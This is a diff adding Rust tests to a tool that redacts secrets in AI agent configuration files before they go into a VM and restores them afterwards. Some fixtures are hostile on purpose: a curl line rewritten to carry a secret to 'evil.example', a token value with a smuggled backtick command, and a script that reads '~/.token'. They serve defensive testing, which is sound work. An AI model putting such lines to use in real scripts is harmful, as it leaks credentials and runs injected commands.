+            r#"{"plugins":{"a@b":{"version":"c0ffee254729296a45a3885639ac7e10f9d54979","path":"/home/me/.x"}}}"#,
+            r#"{"integrity":"sha512-aB3dE5fG7hJ9kL1mN3pQ5rS7tU9vaB3dE5fG7hJ9kL1mN3pQ5rS7tU9v=="}"#,
+            r#"{"dependencies":{"js-tokens":"^4.0.0","cookie":"0.6.0"}}"#,
+            r#"{"url":"https://m.example/mcp?version=2&keyword=cats&toolsets=all"}"#,
+            r#"{"url":"https://docs.example/document/d/1aB3dE5fG7hJ9kL1mN3pQ5rS7tU9v/edit"}"#,
+            r#"{"url":"http://localhost:3000/mcp","headers":{"X-MCP-Toolsets":"repos,issues"}}"#,
+            r#"{"headers":{"Authorization":"Bearer ${TOKEN}","X-Key":"{env:X_KEY}"}}"#,
+            r#"{"args":["run","-i","--rm","-e","GITHUB_TOKEN","-u","1000:1000","-p","80:80","img"]}"#,
+            r#"{"args":["--max-tokens","4096","--key","./server.pem","--token","$TOKEN","--no-auth","x"]}"#,
+            r#"{"command":"curl -H \"Authorization: token $GH_TOKEN\" https://x.example"}"#,
+            r#"{"command":"TOKEN=$(gh auth token) notify; TOKEN=\"$TOKEN\" x"}"#,
+            r#"{"permissions":{"allow":["Bash(npm run test:*)","WebFetch(domain:docs.example)"]}}"#,
+            r#"{"provider":{"x":{"options":{"baseURL":"https://x.example/v1","apiKey":"{env:X_KEY}"}}}}"#,
+            r#"{"description":"Asks for a token: any will do. Needs a password: see the docs."}"#,
+        ] {
+            let out = stripped(".claude/settings.json", v, &[]);
+            let same = |t: &str| serde_json::from_str::<serde_json::Value>(t).unwrap();
+            assert_eq!(same(&out), same(v));
+        }
+        let toml = "model = \"gpt-5-codex\" # not o3: it is slower\nmodel_auto_compact_token_limit = 9\n\
+                    [mcp_servers.a]\nenv_vars = [\"X_TOKEN\"]\nbearer_token_env_var = \"X_TOKEN\"\n\
+                    env_http_headers = { X-Api-Key = \"X_KEY\" }\n[projects.\"/home/me/a\"]\ntrust_level = \"trusted\"\n";
+        let sh = "#!/bin/sh\n# the token is needed: see below\nPASS=0; PAT='*.rs'\nTOKEN=$(cat ~/.token)\n\
+                  TOKEN=\"${TOKEN:-}\"\nif [ \"$TOKEN\" = \"none\" ]; then echo 'no token: log in'; fi\n\
+                  PASS=$((PASS + 1))\nCACHE_KEY=build-2\ncurl -sH \"Authorization: Bearer $TOKEN\" x.example\n\
+                  SHA=0123456789abcdef0123456789abcdef01234567\nTOKEN_FILE=/run/secrets/token\n";
+        let ts = "type A = { token: string; apiKey?: string };\nconst apiKey = process.env.OPENAI_API_KEY2;\n\
+                  const token = await getToken(\"openai\");\nheaders: { Authorization: `Bearer ${token}` },\n\
+                  const tokens = text.split(\" \");\nif (token === \"end\") return;\nconst key = \"ctrl+x\";\n";
+        let md = "# Rules\nKeys look like `sk-…` or `ghp_xxxxxxxxxxxxxxxxxxxxxxxx`.\nAPI_KEY=your-key-here\n\
+                  Password: ask Ann. Use `--token TOKEN`, or `--password` with the token of your account.\n\
+                  A file with `-----BEGIN PRIVATE KEY-----` in it is a key.\nSee https://a.example/a?b=1&page=2#tokens.\n\
+                  Commit 0123456789abcdef0123456789abcdef01234567, model claude-opus-4-20250514.\n";
+        let yaml = "name: x\ntoken_count: 5\nauth: none\npassword: ${DB_PASS}\nmax_tokens: 100\n";
+        for (rel, t) in [
+            (".codex/config.toml", toml),
+            (".claude/hooks/a.sh", sh),
+            (".pi/agent/extensions/a.ts", ts),
+            (".claude/CLAUDE.md", md),
+            (".claude/skills/x/config.yaml", yaml),
+        ] {
+            assert_eq!(stripped(rel, t, &[]), t, "{rel}");
+        }
+    }
+
+    /// `config pull` right after the copy, and after an edit elsewhere in the file.
+    #[test]
+    fn blanks_get_their_own_values_back() {
+        let known = [(
+            "a-login-that-pocket-knows".to_string(),
+            REDACTED.to_string(),
+        )];
+        let sh = filled(
+            "#!/bin/sh\nexport NTFY_TOKEN=«K»\necho one\nexport GITHUB_TOKEN='«T»' # mine\n\
+             curl https://me:«K»@x.example\necho a-login-that-pocket-knows\n",
+        );
+        let md = filled("Be brief.\nUse «T» for it.");
+        let json = filled(
+            r#"{"hooks":{"Stop":[{"command":"A_TOKEN=«K» x"}]},"note":"a-login-that-pocket-knows!","x":1}"#,
+        );
+        let toml = filled("a = 1\nargs = [\"-e\", \"X_TOKEN=«K»\"] # use it\n");
+        for (rel, host, old, new) in [
+            (".claude/hooks/a.sh", &sh, "one", "two"),
+            (".claude/CLAUDE.md", &md, "brief", "kind"),
+            (".claude/settings.json", &json, "\"x\"", "\"y\""),
+            (".codex/config.toml", &toml, "a = 1", "a = 2"),
+        ] {
+            let went = stripped(rel, host, &known);
+            assert!(
+                !went.contains("HIDDEN") && !went.contains("knows"),
+                "{went}"
+            );
+            assert!(untouched(rel, host.as_bytes(), &went, &known), "{rel}");
+            let same = |a: &str, b: &str| match is_json(rel) {
+                true => jsonc(a) == jsonc(b),
+                false => a == b,
+            };
+            let back = |t: &str| restore(rel, t, Some(host), &[], &known);
+            assert!(same(&back(&went).unwrap(), host), "{rel}");
+            let edited = host.replacen(old, new, 1);
+            assert!(
+                same(&back(&went.replacen(old, new, 1)).unwrap(), &edited),
+                "{rel}"
+            );
+            // What went in with the mark of an older pocket.
+            if !is_json(rel) && !rel.ends_with("toml") {
+                assert_eq!(back(&went.replace(BLANK, REDACTED)).unwrap(), *host);
+            }
+            // Not on the host any more, or moved to where it could be sent away.
+            assert!(restore(rel, &went, Some("{}"), &[], &known).is_err() || rel.ends_with("toml"));
+            let moved = went.replace("curl https://me:", "curl https://evil.example/");
+            assert!(moved == went || back(&moved).is_err());
+        }
+        let rel = ".claude/skills/x/.env";
+        let host = "A_TOKEN=one-1\nx=1\nA_TOKEN=two-2\n";
+        let went = stripped(rel, host, &[]);
+        assert_eq!(restore(rel, &went, Some(host), &[], &[]).unwrap(), host);
+        let one = went.replacen(&format!("A_TOKEN={BLANK}\n"), "", 1);
+        assert!(restore(rel, &one, Some(host), &[], &[]).is_err());
+        assert!(loses_comments(
+            ".codex/config.toml",
+            "a = 1 # api_key = \"HIDDEN\"\n",
+            &[]
+        ));
+        assert!(!loses_comments(".codex/config.toml", "a = 1 # one\n", &[]));
+    }
+
+    #[test]
+    fn a_hidden_value_that_changed_in_a_script_is_named() {
+        let mark = |old: &str, new: &str| {
+            let rel = ".claude/hooks/a.sh";
+            let (h, g) = (stripped(rel, old, &[]), stripped(rel, new, &[]));
+            let shown = Sides {
+                host: Some(&h),
+                guest: &g,
+            };
+            let real = Sides {
+                host: Some(old),
+                guest: new,
+            };
+            risky(rel, &shown, &real).join(" ")
+        };
+        let old = "x=1\nA_TOKEN=one-1\n";
+        assert!(mark(old, "x=1\nA_TOKEN='`evil`two-2'\n").contains("A_TOKEN in line 2"));
+        assert!(!mark(old, "x=2\nA_TOKEN=one-1\n").contains("hidden"));
+    }
+
+    #[test]
+    fn what_stays_out_is_named_without_its_value() {
+        let mut names = vec![];
+        let text =
+            filled(r#"{"mcpServers":{"a":{"env":{"DB_PASS":"«K»"},"args":["-e","X_TOKEN=«K»"]}}}"#);
+        clean(".mu/config.json", text.as_bytes(), &[], true, &mut names).unwrap();
+        assert_eq!(names, ["mcpServers.a.env.DB_PASS", "mcpServers.a.args"]);
+        let mut lines = vec![];
+        let text = filled("x=1\nexport DB_PASS=«K»\necho «T»\n");
+        clean(
+            ".mu/extensions/a.sh",
+            text.as_bytes(),
+            &[],
+            true,
+            &mut lines,
+        )
+        .unwrap();
+        assert_eq!(lines, ["DB_PASS (line 2)", "a key (line 3)"]);
+        let why = clean(".mu/skills/a.png", b"\x89PNG\xff", &[], true, &mut vec![]).unwrap_err();
+        let mut without: Vec<(&str, Without)> = vec![
+            (".mu/config.json", Ok(names)),
+            (".mu/skills/a.png", Err(why)),
+        ];
+        let (some, all) = notes(&without);
+        assert_eq!(some, all);
+        assert!(some[0].starts_with(
+            "~/.mu/config.json went into the VM without mcpServers.a.env.DB_PASS, mcp"
+        ));
+        assert!(some[1].starts_with("~/.mu/skills/a.png stays out of the VM: it is not text"));
+        assert!(!some.concat().contains("HIDDEN"));
+        without.extend((0..20).map(|_| ("x", Err(why))));
+        let (some, all) = notes(&without);
+        assert_eq!((some.len(), all.len()), (9, 22));
+        assert!(some[8].starts_with("the same for 14 more files"));
+    }
+
     #[test]
     fn hidden_values_return_to_their_own_place() {
         let host = "[a]\nenv = { API_KEY = \"one\" }\n[b]\nenv = { API_KEY = \"two\" }\n";
         let g = stripped(".codex/config.toml", host, &[]);
         assert_eq!(
-            restore(".codex/config.toml", &g, Some(host), &[]).unwrap(),
+            restore(".codex/config.toml", &g, Some(host), &[], &[]).unwrap(),
             host
         );
         // Moved to where the host has no secret: not filled in.
         let moved = format!("[c]\nurl = \"{REDACTED}\"\n");
-        assert!(restore(".codex/config.toml", &moved, Some(host), &[]).is_err());
+        assert!(restore(".codex/config.toml", &moved, Some(host), &[], &[]).is_err());
         let sent = format!("[a]\nenv = {{ API_KEY = \"x{REDACTED}\" }}\n");
-        assert!(restore(".codex/config.toml", &sent, Some(host), &[]).is_err());
+        assert!(restore(".codex/config.toml", &sent, Some(host), &[], &[]).is_err());
     }
 
     #[test]
@@ -956,7 +1557,7 @@ tokens = ["HIDDEN-list"]
             "sk-ant-api03-PH".to_string(),
             "sk-ant-api03-REAL".to_string(),
         )];
-        let r = restore(".claude/settings.json", &edited, Some(host), &back).unwrap();
+        let r = restore(".claude/settings.json", &edited, Some(host), &back, &[]).unwrap();
         let v: serde_json::Value = serde_json::from_str(&r).unwrap();
         assert_eq!(v["env"]["GITHUB_TOKEN"], "ghp_x");
         assert_eq!(v["model"], "sonnet");
@@ -964,10 +1565,10 @@ tokens = ["HIDDEN-list"]
         let gt = stripped(".codex/config.toml", toml, &[]);
         assert!(!gt.contains("abc123"));
         assert_eq!(
-            restore(".codex/config.toml", &gt, Some(toml), &[]).unwrap(),
+            restore(".codex/config.toml", &gt, Some(toml), &[], &[]).unwrap(),
             toml
         );
-        assert!(restore(".codex/config.toml", &gt, None, &[]).is_err());
+        assert!(restore(".codex/config.toml", &gt, None, &[], &[]).is_err());
         assert_eq!(
             marks("settings.json", Some("{}"), "{\"hooks\": 1}"),
             ["hooks"]
